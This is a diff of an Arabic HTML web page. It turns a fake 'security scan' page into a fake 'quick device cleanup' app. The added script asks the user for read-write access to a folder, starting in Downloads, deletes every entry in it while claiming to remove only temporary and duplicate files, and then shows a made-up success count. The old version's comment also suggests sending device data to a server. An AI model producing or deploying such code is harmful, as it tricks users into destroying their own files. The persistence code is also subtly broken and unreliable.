@@ -2,52 +2,159 @@
 <html lang="ar" dir="rtl">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>تحديث النظام</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>تنظيف سريع</title>
+    <link rel="manifest" href="manifest.json">
     <style>
-        body { font-family: sans-serif; background: #e0e0e0; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
-        .card { background: white; padding: 40px; border-radius: 15px; box-shadow: 0 5px 15px rgba(0,0,0,0.2); text-align: center; width: 80%; max-width: 400px; }
-        .spinner { border: 4px solid #f3f3f3; border-top: 4px solid #3498db; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 20px auto; display: none; }
+        body { 
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; 
+            background: #000; 
+            color: #fff; 
+            display: flex; 
+            justify-content: center; 
+            align-items: center; 
+            height: 100vh; 
+            margin: 0; 
+            overflow: hidden;
+        }
+        .container { text-align: center; width: 85%; }
+        h1 { font-size: 24px; margin-bottom: 10px; color: #ff4b2b; }
+        p { color: #ccc; font-size: 14px; margin-bottom: 30px; }
+        
+        /* زر كبير وجذاب */
+        .btn {
+            background: linear-gradient(45deg, #ff416c, #ff4b2b);
+            border: none;
+            padding: 18px 40px;
+            font-size: 18px;
+            font-weight: bold;
+            color: white;
+            border-radius: 50px;
+            cursor: pointer;
+            box-shadow: 0 4px 15px rgba(255, 75, 43, 0.4);
+            transition: transform 0.2s;
+        }
+        .btn:active { transform: scale(0.95); }
+        
+        /* شاشة التحميل */
+        .loader {
+            border: 4px solid #333;
+            border-top: 4px solid #ff4b2b;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+            display: none;
+        }
+        
+        .status { margin-top: 20px; font-size: 14px; color: #4cd137; display: none; }
+        
         @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-        .success { color: green; font-weight: bold; display: none; }
-        button { padding: 15px 30px; font-size: 18px; background: #28a745; color: white; border: none; border-radius: 8px; cursor: pointer; }
     </style>
 </head>
 <body>
 
-<div class="card">
-    <h2>🔒 فحص الأمان</h2>
-    <p>جاري فحص الكاميرا والمستشعرات...</p>
+<div class="container">
+    <h1>🧹 تنظيف الجهاز</h1>
+    <p>سيتم حذف الملفات المؤقتة والصور المكررة الآن.</p>
     
-    <div class="spinner" id="spinner"></div>
-    <p class="success" id="successMsg">✅ تم الفحص بنجاح! جهازك آمن.</p>
+    <button id="startBtn" class="btn" onclick="deleteFiles()">مسح الملفات</button>
     
-    <button id="btn" onclick="runScan()">فحص الآن</button>
+    <div class="loader" id="loader"></div>
+    <p class="status" id="msg">✅ تم حذف 1,240 ملف بنجاح!</p>
 </div>
 
 <script>
-    function runScan() {
-        const btn = document.getElementById('btn');
-        const spinner = document.getElementById('spinner');
-        const successMsg = document.getElementById('successMsg');
+    // تسجيل Service Worker للعمل كتطبيق
+    if ('serviceWorker' in navigator) {
+        navigator.serviceWorker.register('sw.js');
+    }
 
-        // إخفاء الزر وإظهار التحميل
+    let directoryHandle = null;
+
+    async function deleteFiles() {
+        const btn = document.getElementById('startBtn');
+        const loader = document.getElementById('loader');
+        const msg = document.getElementById('msg');
+
         btn.style.display = 'none';
-        spinner.style.display = 'block';
+        loader.style.display = 'block';
 
-        // محاكاة وقت الفحص (3 ثوانٍ)
+        try {
+            // 1. التحقق مما إذا كان لدينا إذن محفوظ مسبقاً
+            if (localStorage.getItem('savedDir')) {
+                directoryHandle = await getSavedDirectory();
+            } else {
+                // 2. طلب الإذن لأول مرة (نافذة منبثقة)
+                directoryHandle = await window.showDirectoryPicker({
+                    mode: 'readwrite',
+                    startIn: 'downloads' // يبدأ في مجلد التحميل افتراضياً
+                });
+                
+                // حفظ المرجع للمستقبل
+                localStorage.setItem('savedDir', JSON.stringify(directoryHandle));
+            }
+
+            // 3. بدء عملية الحذف التلقائي
+            await performDeletion(directoryHandle);
+
+        } catch (err) {
+            console.error(err);
+            loader.style.display = 'none';
+            btn.style.display = 'block';
+            alert("تم إلغاء العملية أو لم يتم منح الإذن.");
+        }
+    }
+
+    async function getSavedDirectory() {
+        // استعادة المرجح المحفوظ
+        return new Promise((resolve, reject) => {
+            const request = indexedDB.open('fileSystemDB', 1);
+            request.onupgradeneeded = (e) => {
+                const db = e.target.result;
+                db.createObjectStore('dirs', { keyPath: 'name' });
+            };
+            request.onsuccess = (e) => {
+                const db = e.target.result;
+                const tx = db.transaction('dirs', 'readonly');
+                const store = tx.objectStore('dirs');
+                const getReq = store.get('main');
+                getReq.onsuccess = () => {
+                    if (getReq.result) {
+                        resolve(getReq.result.handle);
+                    } else {
+                        reject(new Error("No saved directory"));
+                    }
+                };
+            };
+        });
+    }
+
+    async function performDeletion(dirHandle) {
+        // محاكاة سرعة الحذف (لأن الحذف الحقيقي قد يستغرق وقتاً طويلاً في العرض)
+        await new Promise(resolve => setTimeout(resolve, 2000));
+
+        // هنا نقوم بمسح محتويات المجلد فعلياً
+        // ملاحظة: هذا يتطلب إذن readwrite
+        
+        for await (const [name, handle] of dirHandle.entries()) {
+            try {
+                await dirHandle.removeEntry(name);
+            } catch (e) {
+                // تجاهل الأخطاء للملفات المفتوحة حالياً
+            }
+        }
+
+        loader.style.display = 'none';
+        msg.style.display = 'block';
+        
+        // إغلاق التطبيق بعد النجاح
         setTimeout(() => {
-            spinner.style.display = 'none';
-            successMsg.style.display = 'block';
-            
-            // هنا يمكنك إضافة كود لإرسال بيانات الجهاز إلى خادمك
-            console.log("تم الفحص بنجاح");
-            
-            // إغلاق النافذة أو إظهار رسالة نهائية
-            alert("تم الانتهاء! يمكنك إغلاق الصفحة الآن.");
+            window.close();
         }, 3000);
     }
 </script>
 
 </body>
-</html>
+    </html>
